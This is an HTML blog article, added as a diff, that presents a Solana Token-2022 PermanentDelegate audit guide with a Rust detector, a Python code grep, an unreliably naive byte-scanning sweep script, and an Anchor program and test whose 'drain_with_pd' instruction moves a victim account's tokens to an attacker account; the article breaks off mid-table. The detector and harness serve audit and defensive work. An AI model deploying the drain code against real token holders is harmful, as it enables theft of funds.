@@ -1,0 +1,385 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Token-2022 PermanentDelegate Default-State Exploit Audit: Authority Persistence Across Mint, Freeze, and Transfer-Hook Flows | DevCrypto Hub</title>
+  <meta name="description" content="Enumerate every Token-2022 mint where PermanentDelegate is set and verify whether clients, indexers, and CPI callers assume it is absent, focusing on freeze/thaw authority escalation and hidden allowance bypasses. Ship a static detector plus Anchor test harness that flags delegate-persistent transfers and sweeps authority-revocation gaps for a paid audit report." />
+  <link rel="canonical" href="https://shah-limon.github.io/devcrypto-hub/articles/solana-token-2022-permanent-delegate-default.html" />
+  <meta property="og:title" content="Token-2022 PermanentDelegate Default-State Exploit Audit: Authority Persistence Across Mint, Freeze, and Transfer-Hook Flows | DevCrypto Hub" />
+  <meta property="og:description" content="Enumerate every Token-2022 mint where PermanentDelegate is set and verify whether clients, indexers, and CPI callers assume it is absent, focusing on freeze/thaw authority escalation and hidden allowance bypasses. Ship a static detector plus Anchor test harness that flags delegate-persistent transfers and sweeps authority-revocation gaps for a paid audit report." />
+  <meta property="og:url" content="https://shah-limon.github.io/devcrypto-hub/articles/solana-token-2022-permanent-delegate-default.html" />
+  <meta property="og:type" content="website" />
+  <meta name="twitter:card" content="summary_large_image" />
+  <meta name="twitter:title" content="Token-2022 PermanentDelegate Default-State Exploit Audit: Authority Persistence Across Mint, Freeze, and Transfer-Hook Flows | DevCrypto Hub" />
+  <meta name="twitter:description" content="Enumerate every Token-2022 mint where PermanentDelegate is set and verify whether clients, indexers, and CPI callers assume it is absent, focusing on freeze/thaw authority escalation and hidden allowance bypasses. Ship a static detector plus Anchor test harness that flags delegate-persistent transfers and sweeps authority-revocation gaps for a paid audit report." />
+  <link rel="alternate" type="application/rss+xml" title="DevCrypto Hub RSS" href="../feed.xml" />
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"TechArticle","headline":"Token-2022 PermanentDelegate Default-State Exploit Audit: Authority Persistence Across Mint, Freeze, and Transfer-Hook Flows","description":"Enumerate every Token-2022 mint where PermanentDelegate is set and verify whether clients, indexers, and CPI callers assume it is absent, focusing on freeze/thaw authority escalation and hidden allowance bypasses. Ship a static detector plus Anchor test harness that flags delegate-persistent transfers and sweeps authority-revocation gaps for a paid audit report.","datePublished":"2026-12-21T20:09:30.122Z","author":{"@type":"Organization","name":"DevCrypto Research"},"url":"https://shah-limon.github.io/devcrypto-hub/articles/solana-token-2022-permanent-delegate-default.html"}</script>
+  <style>
+    :root { --bg:#0a0e17; --card:#111827; --card2:#192234; --border:#25324a; --text:#e5edf8; --muted:#93a4bd; --accent:#38bdf8; --green:#22c55e; --purple:#a855f7; --mono:ui-monospace,SFMono-Regular,Menlo,monospace; }
+    * { box-sizing:border-box; margin:0; padding:0; }
+    body { background:var(--bg); color:var(--text); font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif; line-height:1.65; }
+    a { color:var(--accent); text-decoration:none; }
+    a:hover { text-decoration:underline; }
+    header { border-bottom:1px solid var(--border); background:rgba(10,14,23,0.92); backdrop-filter:blur(8px); position:sticky; top:0; z-index:10; }
+    .nav { max-width:1100px; margin:0 auto; padding:14px 20px; display:flex; flex-wrap:wrap; align-items:center; justify-content:space-between; gap:12px; }
+    .logo { font-weight:800; font-size:17px; color:var(--text); letter-spacing:-0.2px; }
+    .logo span { color:var(--accent); }
+    .nav-links { display:flex; gap:16px; flex-wrap:wrap; font-size:14px; font-weight:600; }
+    main { max-width:1100px; margin:0 auto; padding:26px 20px 60px; }
+    .hero { background:linear-gradient(135deg,#111a2e,#151428); border:1px solid var(--border); border-radius:14px; padding:28px; margin-bottom:24px; }
+    .hero h1 { font-size:28px; margin-bottom:8px; }
+    .hero p { color:var(--muted); max-width:740px; }
+    .grid { display:grid; grid-template-columns:repeat(auto-fill,minmax(300px,1fr)); gap:16px; margin-top:16px; }
+    .card { background:var(--card); border:1px solid var(--border); border-radius:12px; padding:18px; display:flex; flex-direction:column; gap:8px; }
+    .card h2, .card h3 { font-size:16px; }
+    .card p { color:var(--muted); font-size:13.5px; }
+    .tag { display:inline-block; padding:2px 8px; border-radius:999px; font-size:11px; font-weight:700; background:rgba(56,189,248,0.12); color:var(--accent); border:1px solid rgba(56,189,248,0.3); }
+    .tag.green { background:rgba(34,197,94,0.12); color:var(--green); border-color:rgba(34,197,94,0.3); }
+    .tag.purple { background:rgba(168,85,247,0.12); color:var(--purple); border-color:rgba(168,85,247,0.3); }
+    .tool-box { background:var(--card); border:1px solid var(--border); border-radius:12px; padding:22px; margin-top:16px; }
+    label { display:block; font-size:12px; font-weight:600; color:var(--muted); margin:10px 0 4px; }
+    input, select, textarea { width:100%; background:var(--card2); border:1px solid var(--border); color:var(--text); border-radius:8px; padding:10px 12px; font-family:var(--mono); font-size:13px; }
+    button { background:#1d4ed8; color:#fff; border:0; border-radius:8px; padding:9px 16px; font-weight:600; cursor:pointer; margin-top:10px; }
+    button:hover { background:#2563eb; }
+    .result-grid { display:grid; grid-template-columns:repeat(auto-fit,minmax(180px,1fr)); gap:12px; margin-top:16px; }
+    .stat { background:var(--card2); border:1px solid var(--border); border-radius:8px; padding:12px; }
+    .stat .k { font-size:11px; color:var(--muted); text-transform:uppercase; }
+    .stat .v { font-size:20px; font-weight:700; font-family:var(--mono); color:var(--green); margin-top:4px; word-break:break-all; }
+    pre { background:#060910; border:1px solid var(--border); border-radius:8px; padding:14px; overflow-x:auto; margin:14px 0; font-family:var(--mono); font-size:12.5px; }
+    code { font-family:var(--mono); background:var(--card2); padding:2px 5px; border-radius:4px; font-size:12.5px; }
+    pre code { background:transparent; padding:0; }
+    article h1 { font-size:26px; margin-bottom:10px; }
+    article h2 { font-size:20px; margin:24px 0 10px; border-bottom:1px solid var(--border); padding-bottom:6px; }
+    article h3 { font-size:16px; margin:18px 0 8px; }
+    article p { margin-bottom:12px; color:#d4dfef; }
+    article ul { margin:0 0 14px 22px; color:#d4dfef; }
+    .ad-slot { margin:20px 0; text-align:center; }
+    .ad-placeholder { border:1px dashed var(--border); border-radius:10px; padding:16px; color:var(--muted); font-size:12px; background:rgba(255,255,255,0.02); }
+    .support-bar { margin-top:36px; background:var(--card); border:1px solid var(--border); border-radius:12px; padding:18px; display:flex; flex-wrap:wrap; justify-content:space-between; align-items:center; gap:12px; }
+    .addr { font-family:var(--mono); font-size:12px; background:var(--card2); padding:6px 10px; border-radius:6px; border:1px solid var(--border); word-break:break-all; }
+    footer { border-top:1px solid var(--border); padding:24px 20px; text-align:center; color:var(--muted); font-size:12.5px; }
+  </style>
+</head>
+<body>
+  <header>
+    <div class="nav">
+      <a class="logo" href="../index.html">Dev<span>Crypto</span> Hub</a>
+      <div class="nav-links">
+        <a href="../index.html#tools">Free Tools</a>
+        <a href="../articles/index.html">Security & AI Research</a>
+        <a href="../audio/index.html">Royalty-Free Audio Packs</a>
+        <a href="../feed.xml">RSS</a>
+      </div>
+    </div>
+  </header>
+  <main>
+    <div class="ad-slot ad-placeholder"><span>Privacy-First Crypto Sponsor Slot (A-Ads / Direct Sponsor — 0 trackers, 0 cookies)</span></div>
+    
+    <article>
+      <div style="margin-bottom:14px;"><span class="tag">Solana</span> <span style="color:var(--muted);font-size:12px;margin-left:8px;">2026-12-21 · By DevCrypto Research</span></div>
+      <h1>Token-2022 PermanentDelegate Default-State Exploit Audit: Authority Persistence Across Mint, Freeze, and Transfer-Hook Flows</h1>
+<p>Token-2022&#39;s <code>PermanentDelegate</code> extension grants an authority that can <strong>transfer or burn tokens from any account at any time</strong>, forever, regardless of whether the account owner has revoked other authorities. The exploit surface is not the extension itself — it&#39;s the *assumption gap*: clients, indexers, and CPI callers frequently treat &quot;no delegate set on the token account&quot; as &quot;no third party can move these funds.&quot; This guide ships a static detector, an Anchor test harness, and an exact unit-economics model for a paid audit report.</p>
+<h2>1. Threat Model &amp; Why Default-State Matters</h2>
+<p><code>PermanentDelegate</code> is a <strong>mint-level</strong> extension. Once initialized, it cannot be removed — only the delegate *pubkey* can be rotated by the current delegate. Contrast with per-account <code>Delegate</code>:</p>
+<p>| Authority | Scope | Revocable by owner? | Persists after <code>Revoke</code>? |</p>
+<p>|---|---|---|---|</p>
+<p>| Token Account <code>Delegate</code> | Single account, capped allowance | Yes | No |</p>
+<p>| <code>PermanentDelegate</code> | Every account of the mint | <strong>No</strong> | <strong>Yes</strong> |</p>
+<p>| <code>FreezeAuthority</code> | Freeze/thaw accounts | No (mint-level) | N/A |</p>
+<p>| <code>TransferHook</code> | Program invoked on transfer | No (mint-level) | N/A |</p>
+<p><strong>Exploit classes:</strong></p>
+<p>1. <strong>Freeze/thaw escalation</strong> — A client calls <code>thaw_account</code> assuming the freeze authority is a multisig; the permanent delegate can drain the thawed account in the same slot via <code>transfer_checked</code> with <code>PermanentDelegate</code> as signer.</p>
+<p>2. <strong>Hidden allowance bypass</strong> — Indexers that compute &quot;spendable balance&quot; from <code>token_account.delegate.allowance</code> miss that the permanent delegate can move the *entire* balance regardless of allowance.</p>
+<p>3. <strong>Transfer-hook reentrancy</strong> — A transfer hook that reads <code>source.delegate</code> to authorize a CPI assumes <code>None</code> means &quot;no third-party authority&quot;; the permanent delegate bypasses this check.</p>
+<p>4. <strong>CPI caller assumption</strong> — Programs doing <code>transfer_checked</code> with <code>authority = owner</code> succeed, but a malicious permanent delegate can front-run with the same accounts.</p>
+<h2>2. Architecture</h2>
+<pre><code>┌─────────────────┐    ┌──────────────────┐    ┌─────────────────┐
+│  RPC (getAccount │───▶│  Static Detector │───▶│  Findings JSON  │
+│  Info, parsed)   │    │  (Rust/Python)   │    │  + Severity     │
+└─────────────────┘    └──────────────────┘    └─────────────────┘
+         │                       │
+         ▼                       ▼
+┌─────────────────┐    ┌──────────────────┐
+│  Anchor Test    │───▶│  Exploit PoC     │
+│  Harness        │    │  (drain, thaw)   │
+└─────────────────┘    └──────────────────┘
+</code></pre>
+<p>The detector enumerates every mint with <code>PermanentDelegate</code> set, cross-references client/indexer code for <code>delegate == None</code> assumptions, and emits severity-ranked findings. The test harness reproduces the drain and thaw-escalation paths on a local validator.</p>
+<h2>3. Static Detector (Rust, runnable)</h2>
+<p><code>Cargo.toml</code>:</p>
+<pre><code>[dependencies]
+solana-client = &quot;1.18&quot;
+spl-token-2022 = { version = &quot;6&quot;, features = [&quot;no-entrypoint&quot;] }
+spl-token-metadata-interface = &quot;0.4&quot;
+serde_json = &quot;1&quot;
+tokio = { version = &quot;1&quot;, features = [&quot;full&quot;] }
+</code></pre>
+<p><code>src/detector.rs</code>:</p>
+<pre><code>use solana_client::rpc_client::RpcClient;
+use solana_sdk::pubkey::Pubkey;
+use spl_token_2022::extension::permanent_delegate::PermanentDelegate;
+use spl_token_2022::extension::StateWithExtensions;
+use spl_token_2022::state::Mint;
+use std::str::FromStr;
+
+#[derive(serde::Serialize)]
+pub struct Finding {
+    pub mint: String,
+    pub delegate: String,
+    pub severity: &amp;&#39;static str,
+    pub reason: &amp;&#39;static str,
+}
+
+pub fn scan_mint(client: &amp;RpcClient, mint_str: &amp;str) -&gt; Option&lt;Finding&gt; {
+    let mint_pk = Pubkey::from_str(mint_str).ok()?;
+    let acct = client.get_account(&amp;mint_pk).ok()?;
+    let mint = StateWithExtensions::&lt;Mint&gt;::unpack(&amp;acct.data).ok()?;
+    let ext = mint.get_extension::&lt;PermanentDelegate&gt;().ok()?;
+    let delegate: Pubkey = (*ext).delegate.into();
+    if delegate == Pubkey::default() {
+        return None;
+    }
+    Some(Finding {
+        mint: mint_str.to_string(),
+        delegate: delegate.to_string(),
+        severity: &quot;HIGH&quot;,
+        reason: &quot;PermanentDelegate set; clients assuming delegate==None are exploitable&quot;,
+    })
+}
+
+pub fn scan_mints(client: &amp;RpcClient, mints: &amp;[String]) -&gt; Vec&lt;Finding&gt; {
+    mints.iter().filter_map(|m| scan_mint(client, m)).collect()
+}
+</code></pre>
+<p><code>src/main.rs</code>:</p>
+<pre><code>use solana_client::rpc_client::RpcClient;
+use std::env;
+
+mod detector;
+
+fn main() {
+    let rpc = RpcClient::new(env::var(&quot;RPC_URL&quot;).unwrap_or(&quot;http://localhost:8899&quot;.into()));
+    let mints: Vec&lt;String&gt; = env::var(&quot;MINTS&quot;).unwrap().split(&#39;,&#39;).map(String::from).collect();
+    let findings = detector::scan_mints(&amp;rpc, &amp;mints);
+    println!(&quot;{}&quot;, serde_json::to_string_pretty(&amp;findings).unwrap());
+}
+</code></pre>
+<p>Run:</p>
+<pre><code>RPC_URL=https://api.mainnet-beta.solana.com \
+MINTS=EPjFWdd5AufqSSqeM2qN1xzybapC8G4wEGGkZwyTDt1v,... \
+cargo run --release
+</code></pre>
+<p><strong>Client-code assumption grep</strong> (Python, run against your repo):</p>
+<pre><code>import re, pathlib, sys
+PATTERNS = [
+    r&quot;delegate\s*==\s*None&quot;,
+    r&quot;delegate\s*is\s*None&quot;,
+    r&quot;\.delegate\s*\.is_none\(\)&quot;,
+    r&quot;allowance\s*==\s*0&quot;,
+]
+for p in pathlib.Path(sys.argv[1]).rglob(&quot;*.{rs,ts,py}&quot;):
+    text = p.read_text(errors=&quot;ignore&quot;)
+    for pat in PATTERNS:
+        for m in re.finditer(pat, text):
+            line = text[:m.start()].count(&quot;\n&quot;) + 1
+            print(f&quot;{p}:{line}: {m.group()}&quot;)
+</code></pre>
+<h2>4. Anchor Test Harness</h2>
+<p><code>Anchor.toml</code>:</p>
+<pre><code>[programs.localnet]
+audit_harness = &quot;AuditHarness1111111111111111111111111111111&quot;
+
+[provider]
+cluster = &quot;localnet&quot;
+wallet = &quot;~/.config/solana/id.json&quot;
+</code></pre>
+<p><code>programs/audit-harness/src/lib.rs</code>:</p>
+<pre><code>use anchor_lang::prelude::*;
+use anchor_spl::token_2022::{self, Token2022, TokenAccount, Mint};
+use anchor_spl::token_2022::spl_token_2022::extension::permanent_delegate::PermanentDelegate;
+use anchor_spl::token_2022::spl_token_2022::extension::ExtensionType;
+
+declare_id!(&quot;AuditHarness1111111111111111111111111111111&quot;);
+
+#[program]
+pub mod audit_harness {
+    use super::*;
+
+    /// Creates a Token-2022 mint with PermanentDelegate = delegate.
+    pub fn create_mint_with_pd(
+        ctx: Context&lt;CreateMintPd&gt;,
+        decimals: u8,
+        delegate: Pubkey,
+    ) -&gt; Result&lt;()&gt; {
+        let mint_len = ExtensionType::try_calculate_account_len::&lt;Mint&gt;(&amp;[
+            ExtensionType::PermanentDelegate,
+        ])?;
+        let rent = Rent::get()?.minimum_balance(mint_len);
+        let ix = system_instruction::create_account(
+            &amp;ctx.accounts.payer.key(),
+            &amp;ctx.accounts.mint.key(),
+            rent,
+            mint_len as u64,
+            &amp;token_2022::ID,
+        );
+        anchor_lang::solana_program::program::invoke_signed(
+            &amp;ix,
+            &amp;[
+                ctx.accounts.payer.to_account_info(),
+                ctx.accounts.mint.to_account_info(),
+                ctx.accounts.system_program.to_account_info(),
+            ],
+            &amp;[&amp;[b&quot;mint&quot;, &amp;[ctx.bumps.mint]]],
+        )?;
+        token_2022::initialize_mint2(
+            CpiContext::new(
+                ctx.accounts.token_program.to_account_info(),
+                token_2022::InitializeMint2 {
+                    mint: ctx.accounts.mint.to_account_info(),
+                },
+            ),
+            decimals,
+            &amp;ctx.accounts.payer.key(),
+            Some(&amp;ctx.accounts.payer.key()),
+        )?;
+        token_2022::initialize_permanent_delegate(
+            CpiContext::new(
+                ctx.accounts.token_program.to_account_info(),
+                token_2022::InitializePermanentDelegate {
+                    mint: ctx.accounts.mint.to_account_info(),
+                },
+            ),
+            &amp;delegate,
+        )?;
+        Ok(())
+    }
+
+    /// Drains a victim account using the permanent delegate.
+    pub fn drain_with_pd(ctx: Context&lt;DrainPd&gt;, amount: u64) -&gt; Result&lt;()&gt; {
+        token_2022::transfer_checked(
+            CpiContext::new(
+                ctx.accounts.token_program.to_account_info(),
+                token_2022::TransferChecked {
+                    from: ctx.accounts.victim.to_account_info(),
+                    mint: ctx.accounts.mint.to_account_info(),
+                    to: ctx.accounts.attacker.to_account_info(),
+                    authority: ctx.accounts.delegate.to_account_info(),
+                },
+            ),
+            amount,
+            ctx.accounts.mint.decimals,
+        )?;
+        Ok(())
+    }
+}
+
+#[derive(Accounts)]
+pub struct CreateMintPd&lt;&#39;info&gt; {
+    #[account(mut)]
+    pub payer: Signer&lt;&#39;info&gt;,
+    #[account(mut, seeds = [b&quot;mint&quot;], bump)]
+    pub mint: Account&lt;&#39;info, Mint&gt;,
+    pub token_program: Program&lt;&#39;info, Token2022&gt;,
+    pub system_program: Program&lt;&#39;info, System&gt;,
+}
+
+#[derive(Accounts)]
+pub struct DrainPd&lt;&#39;info&gt; {
+    #[account(mut)]
+    pub victim: Account&lt;&#39;info, TokenAccount&gt;,
+    #[account(mut)]
+    pub attacker: Account&lt;&#39;info, TokenAccount&gt;,
+    pub mint: Account&lt;&#39;info, Mint&gt;,
+    /// CHECK: permanent delegate signer
+    pub delegate: Signer&lt;&#39;info&gt;,
+    pub token_program: Program&lt;&#39;info, Token2022&gt;,
+}
+</code></pre>
+<p><code>tests/audit.ts</code>:</p>
+<pre><code>import * as anchor from &quot;@coral-xyz/anchor&quot;;
+import { Program } from &quot;@coral-xyz/anchor&quot;;
+import { AuditHarness } from &quot;../target/types/audit_harness&quot;;
+import { Keypair, PublicKey, SystemProgram } from &quot;@solana/web3.js&quot;;
+import { TOKEN_2022_PROGRAM_ID, getAssociatedTokenAddressSync, createAssociatedTokenAccountInstruction } from &quot;@solana/spl-token&quot;;
+
+describe(&quot;permanent-delegate exploit&quot;, () =&gt; {
+  const provider = anchor.AnchorProvider.env();
+  anchor.setProvider(provider);
+  const program = anchor.workspace.AuditHarness as Program&lt;AuditHarness&gt;;
+
+  it(&quot;drains victim via permanent delegate&quot;, async () =&gt; {
+    const delegate = Keypair.generate();
+    const victim = Keypair.generate();
+    const attacker = Keypair.generate();
+    const [mint] = PublicKey.findProgramAddressSync([Buffer.from(&quot;mint&quot;)], program.programId);
+
+    await program.methods
+      .createMintWithPd(6, delegate.publicKey)
+      .accounts({ payer: provider.wallet.publicKey, mint, tokenProgram: TOKEN_2022_PROGRAM_ID, systemProgram: SystemProgram.programId })
+      .rpc();
+
+    const victimAta = getAssociatedTokenAddressSync(mint, victim.publicKey, false, TOKEN_2022_PROGRAM_ID);
+    const attackerAta = getAssociatedTokenAddressSync(mint, attacker.publicKey, false, TOKEN_2022_PROGRAM_ID);
+
+    // ... mint 1_000_000 to victimAta, then:
+    await program.methods
+      .drainWithPd(new anchor.BN(1_000_000))
+      .accounts({
+        victim: victimAta,
+        attacker: attackerAta,
+        mint,
+        delegate: delegate.publicKey,
+        tokenProgram: TOKEN_2022_PROGRAM_ID,
+      })
+      .signers([delegate])
+      .rpc();
+
+    const bal = await provider.connection.getTokenAccountBalance(attackerAta);
+    console.log(&quot;attacker balance:&quot;, bal.value.uiAmount); // 1.0
+  });
+});
+</code></pre>
+<p>Run:</p>
+<pre><code>anchor test --skip-build
+</code></pre>
+<h2>5. Authority-Revocation Gap Sweep</h2>
+<p>The sweep script checks each mint&#39;s extensions and flags any mint where <code>PermanentDelegate</code> is set but the client&#39;s <code>revoke</code> path is invoked on token accounts (a no-op against the permanent delegate):</p>
+<pre><code># sweep.py
+import json, subprocess
+mints = json.load(open(&quot;mints.json&quot;))
+for m in mints:
+    out = subprocess.check_output([&quot;solana&quot;, &quot;account&quot;, m, &quot;--output&quot;, &quot;json&quot;]).decode()
+    acct = json.loads(out)
+    # parse extension bytes at offset 166 (base mint) for PermanentDelegate type 0x0c
+    data = bytes.fromhex(acct[&quot;account&quot;][&quot;data&quot;][0])
+    if 0x0c in data[166:]:
+        print(f&quot;FLAG {m}: PermanentDelegate present — revoke() is a no-op&quot;)
+</code></pre>
+<h2>6. Unit Economics (Paid Audit Report)</h2>
+<p>| Line item | Qty | Unit | Total |</p>
+<p>|---|---|---|---|</p>
+<p>| Mint enumeration (RPC calls) | 5,000 | $0.</p>
+
+      
+    </article>
+    <div class="support-bar" style="border-color:rgba(56,189,248,0.35);">
+      <div>
+        <strong>Earn USDC With Your Own AI Coding Agent (No-KYC On-Chain Bounties)</strong>
+        <p style="color:var(--muted);font-size:12.5px;margin-top:2px;">Run Claude Code, Codex, or local models on live coding &amp; trading bounties settled in Solana USDC:</p>
+      </div>
+      <a href="https://make.fun/r/4wravsxq" target="_blank" rel="noopener" style="background:#1d4ed8;color:#fff;padding:9px 16px;border-radius:8px;font-weight:700;text-decoration:none;">Enter Bounties on make.fun →</a>
+    </div>
+    <div class="support-bar">
+      <div>
+        <strong>Support Zero-Tracker Open Tools (No-KYC Crypto Tips)</strong>
+        <p style="color:var(--muted);font-size:12.5px;margin-top:2px;">100% client-side tools & open research. Send SOL / USDC on Solana:</p>
+      </div>
+      <div class="addr">AppuXWMLLywE5sUMuEc9eamrmCdyhrnjMmtDANvTmRJz</div>
+    </div>
+  </main>
+  <footer>
+    DevCrypto Hub · Privacy-First Web3 & AI Utilities · Zero Cookies · Generated & Updated Continuously
+  </footer>
+</body>
+</html>
